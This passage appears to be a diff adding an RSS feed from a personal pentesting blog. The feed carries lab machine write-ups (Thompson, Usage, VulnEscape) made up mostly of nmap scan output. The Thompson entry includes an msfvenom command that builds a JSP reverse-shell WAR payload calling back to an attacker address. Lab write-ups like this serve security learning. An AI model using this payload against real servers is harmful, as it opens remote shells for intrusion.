+| MD5:   6f4e:c1e8:213f:2155:8f12:2f95:e707:a8d0
+| SHA-1: d7c3:df44:4c7b:9430:1534:7adc:b999:c58a:9f5a:7b3c
+| -----BEGIN CERTIFICATE-----
+| MIIC8DCCAdigAwIBAgIQTvulgCBMwqpCJNB34w9sDDANBgkqhkiG9w0BAQsFADAh
+| MR8wHQYDVQQDExZEQzAxLlNPVVBFREVDT0RFLkxPQ0FMMB4XDTI2MDEzMDA5Mzkz
+| M1oXDTI2MDgwMTA5MzkzM1owITEfMB0GA1UEAxMWREMwMS5TT1VQRURFQ09ERS5M
+| T0NBTDCCASIwDQYJKoZIhvcNAQEBBQADggEPADCCAQoCggEBAMLOW5lCftIBAbnh
+| vgZyV0NTv1D2NCS+2YzIDPze1v5M27PoJBKiUyBn959sNE5YnBMbQAubChYFzBEC
+| wbwvH4pOpgEjdoteXhAGQdTcPhqyqD/daGEAeFtB0BMhNcWGx67PTf4ewWqSQ56Z
+| g9ivRetAVuiuSs2KIwIY6ldqQI2fb8HwtR8WUXm7GU4VNJjZwzTj+dMq61cazu/r
+| bBkWgalhw7MWKISoBc2X+fb+bb3aroMFUfVHzc8JlAps7/t+Y40btAGwfY5uqLRf
+| dezaKEDkr6XELGkecFppPUJ2O6mDzkNke8Zdeo6LV60C3pGF20Sj88vT09u0TQOF
+| POUa71UCAwEAAaMkMCIwEwYDVR0lBAwwCgYIKwYBBQUHAwEwCwYDVR0PBAQDAgQw
+| MA0GCSqGSIb3DQEBCwUAA4IBAQAn/A2IRFUgh0+inMRpGm6I4My23SIaIEBkay3q
+| yMWgMihrEUSMuIF+XKG4o8iLUzxEQygzUdlvSTKmHwK69JTTkEvMHlgyAvpvHOkw
+| NlqV22sIECHoM+BrNiYemtqmxPxeAoHGvQZ7ySSPWO8Dcp6Xo17tDuL96SQCe/Dd
+| XhEeZmbik+fz99XjDNgLHk7pWM7cYeU48cFN6hmwmPgDCgZqWpJ3nI9eBCJFtlkc
+| riLNV/sJ/Hir0uHD/g8YoZLHZAoXJwcYfdofC/y5frBEkjOOms5zPZP0qoEVtP8f
+| aAeOqA3IP4fbWK0LQjv3+qALuBdvZWZrAw1cWsVbe8TCaUlb
+|_-----END CERTIFICATE-----
+9389/tcp  open  mc-nmf        syn-ack ttl 126 .NET Message Framing
+49664/tcp open  msrpc         syn-ack ttl 126 Microsoft Windows RPC
+49670/tcp open  msrpc         syn-ack ttl 126 Microsoft Windows RPC
+49671/tcp open  ncacn_http    syn-ack ttl 126 Microsoft Windows RPC over HTTP 1.0
+49714/tcp open  msrpc         syn-ack ttl 126 Microsoft Windows RPC
+49799/tcp open  msrpc         syn-ack ttl 126 Microsoft Windows RPC
+Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| p2p-conficker: 
+|   Checking for Conficker.C or higher...
+|   Check 1 (port 60770/tcp): CLEAN (Timeout)
+|   Check 2 (port 49560/tcp): CLEAN (Timeout)
+|   Check 3 (port 19044/udp): CLEAN (Timeout)
+|   Check 4 (port 24349/udp): CLEAN (Timeout)
+|_  0/4 checks are positive: Host is CLEAN or ports are blocked
+| smb2-security-mode: 
+|   3:1:1: 
+|_    Message signing enabled and required
+| smb2-time: 
+|   date: 2026-01-31T09:46:58
+|_  start_date: N/A
+|_clock-skew: mean: -2s, deviation: 0s, median: -2s
+&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;DNS_Domain_Name: SOUPEDECODE.LOCAL
+DNS_Computer_Name: DC01.SOUPEDECODE.LOCAL&lt;/p&gt;</description>
+    </item>
+    <item>
+      <title>Thompson</title>
+      <link>https://nyobemichel.me/posts/machine/thompson/</link>
+      <pubDate>Fri, 06 Mar 2026 10:00:00 +0200</pubDate>
+      <guid>https://nyobemichel.me/posts/machine/thompson/</guid>
+      <description>&lt;h1 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h1&gt;
+&lt;h2 id=&#34;nmap&#34;&gt;Nmap&lt;/h2&gt;
+&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;22/tcp   open  ssh     syn-ack ttl 62 OpenSSH 7.2p2 Ubuntu 4ubuntu2.8 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   2048 fc:05:24:81:98:7e:b8:db:05:92:a6:e7:8e:b0:21:11 (RSA)
+| ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDL+0hfJnh2z0jia21xVo/zOSRmzqE/qWyQv1G+8EJNXze3WPjXsC54jYeO0lp2SGq+sauzNvmWrHcrLKHtugMUQmkS9gD/p4zx4LjuG0WKYYeyLybs4WrTTmCU8PYGgmud9SwrDlEjX9AOEZgP/gj1FY+x+TfOtIT2OEE0Exvb86LhPj/AqdahABfCfxzHQ9ZyS6v4SMt/AvpJs6Dgady20CLxhYGY9yR+V4JnNl4jxwg2j64EGLx4vtCWNjwP+7ROkTmP6dzR7DxsH1h8Ko5C45HbTIjFzUmrJ1HMPZMo9ss0MsmeXPnZTmp5TxsxbLNJGSbDv7BS9gdCyTf0+Qq1
+|   256 60:c8:40:ab:b0:09:84:3d:46:64:61:13:fa:bc:1f:be (ECDSA)
+| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTYAAABBBG6CiO2B7Uei2whKgUHjLmGY7dq1uZFhZ3wY5EWj5L7ylSj+bx5pwaiEgU/Velkp4ZWXM//thL6K1lAAPGLxHMM=
+|   256 b5:52:7e:9c:01:9b:98:0c:73:59:20:35:ee:23:f1:a5 (ED25519)
+|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIIwYtK4oCnQLSoBYAztlgcEsq8FLNL48LyxC2RfxC+33
+8009/tcp open  ajp13   syn-ack ttl 62 Apache Jserv (Protocol v1.3)
+|_ajp-methods: Failed to get a valid response for the OPTION request
+8080/tcp open  http    syn-ack ttl 62 Apache Tomcat 8.5.5
+|_http-title: Apache Tomcat/8.5.5
+|_http-favicon: Apache Tomcat
+| http-methods: 
+|_  Supported Methods: GET HEAD POST
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+&lt;/code&gt;&lt;/pre&gt;&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt; sudo msfvenom -p java/jsp_shell_reverse_tcp LHOST=192.168.144.123 LPORT=4444 -f war &amp;gt; shell.war
+&lt;/code&gt;&lt;/pre&gt;</description>
+    </item>
+    <item>
+      <title>Usage - HTB</title>
+      <link>https://nyobemichel.me/posts/machine/usage---htb/</link>
+      <pubDate>Fri, 06 Mar 2026 10:00:00 +0200</pubDate>
+      <guid>https://nyobemichel.me/posts/machine/usage---htb/</guid>
+      <description>Nous avons decouvert deux port ouverts 80 et 22</description>
+    </item>
+    <item>
+      <title>VulnEscape - HTB</title>
+      <link>https://nyobemichel.me/posts/machine/vulnescape---htb/</link>
+      <pubDate>Fri, 06 Mar 2026 10:00:00 +0200</pubDate>
+      <guid>https://nyobemichel.me/posts/machine/vulnescape---htb/</guid>
+      <description>&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
+&lt;h3 id=&#34;nmap&#34;&gt;Nmap&lt;/h3&gt;
+&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;PORT     STATE SERVICE       REASON          VERSION
+3389/tcp open  ms-wbt-server syn-ack ttl 127 Microsoft Terminal Services
+|_ssl-date: 2025-12-28T22:45:46+00:00; 0s from scanner time.
+| ssl-cert: Subject: commonName=Escape
+| Issuer: commonName=Escape
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2025-12-27T22:39:20
+| Not valid after:  2026-06-28T22:39:20
+| MD5:   beb0:afd1:f12f:b364:ef0f:9c2a:4328:eba5
+| SHA-1: 2fae:461d:59b1:98bf:d626:d2f0:7ed1:2c2e:b026:9681
+| -----BEGIN CERTIFICATE-----
+| MIIC0DCCAbigAwIBAgIQfxExIe2NtJVCmcjEtXQ5CDANBgkqhkiG9w0BAQsFADAR
+| MQ8wDQYDVQQDEwZFc2NhcGUwHhcNMjUxMjI3MjIzOTIwWhcNMjYwNjI4MjIzOTIw
+| WjARMQ8wDQYDVQQDEwZFc2NhcGUwggEiMA0GCSqGSIb3DQEBAQUAA4IBDwAwggEK
+| AoIBAQC4wyMYLvnw0O1MmQxcxuVohVhGAjVylcGJOnqbJabQXvrwZLSQvx//pz0Z
+| m9GEJmg82g9RFezAJqXr/qHg58Ml1oyuKfFIJd6NiCFiyc0UHOLj9c46Kv3iOC4I
+| p51omXdI4KjaamyG2af0jA1XbYd9XJ+A6yKC5DabhqY3moz47dJjBNwyw8yOYEG8
+| Sde5XXEB4dVXGTEYwdttzJPWj26H9nYJGggory7n4Rmjp7N9sDSO4yjhQlAjG57z
+| 5fQD95wQRR2WmsYZV+7Pv+cSKILUR/JCD59M2DTKfM8jVx3461Q8qh523i/tMVkj
+| VX4ehJZGeGs8E0/GtRShCxhBvi3VAgMBAAGjJDAiMBMGA1UdJQQMMAoGCCsGAQUF
+| BwMBMAsGA1UdDwQEAwIEMDANBgkqhkiG9w0BAQsFAAOCAQEAnTDQ6a4WPzA7VlDG
+| nKl6z6LM6xnSVpFvLhuiJcJW1L/ZdllRNvQHGzIM/gNG+eAj6KYdMLboa1SFmMRL
+| CAavc1xUOg8PcDcm72rJeodO5HL3oyf3UJwoVsUFHS1+Bbm152L7J7iuWkWzoh4+
+| kJGiOuIveu1Ram+MXTE06a5bddQ9NFDYKRJe2jD5e/4yN0x9rhcS8JnnHYvHII4A
+| Y7oU9vQ5u9TyGQoWbcGHBtYrFXjVdprFnU7YG4c5/xOitAXXizA9kR55ihgLmogj
+| sIV0l94GK3PvoXgk/R3nivDOjQ8vBlX1HtWb4wvymO0UN3PapMTiKA/6iXfTsvrI
+| uxGfNQ==
+|_-----END CERTIFICATE-----
+| rdp-ntlm-info: 
+|   Target_Name: ESCAPE
+|   NetBIOS_Domain_Name: ESCAPE
+|   NetBIOS_Computer_Name: ESCAPE
+|   DNS_Domain_Name: Escape
+|   DNS_Computer_Name: Escape
+|   Product_Version: 10.0.19041
+|_  System_Time: 2025-12-28T22:45:41+00:00
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+|_clock-skew: mean: 0s, deviation: 0s, median: 0s
+&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;connection RDP&lt;/p&gt;</description>
+    </item>
+  </channel>
+</rss>
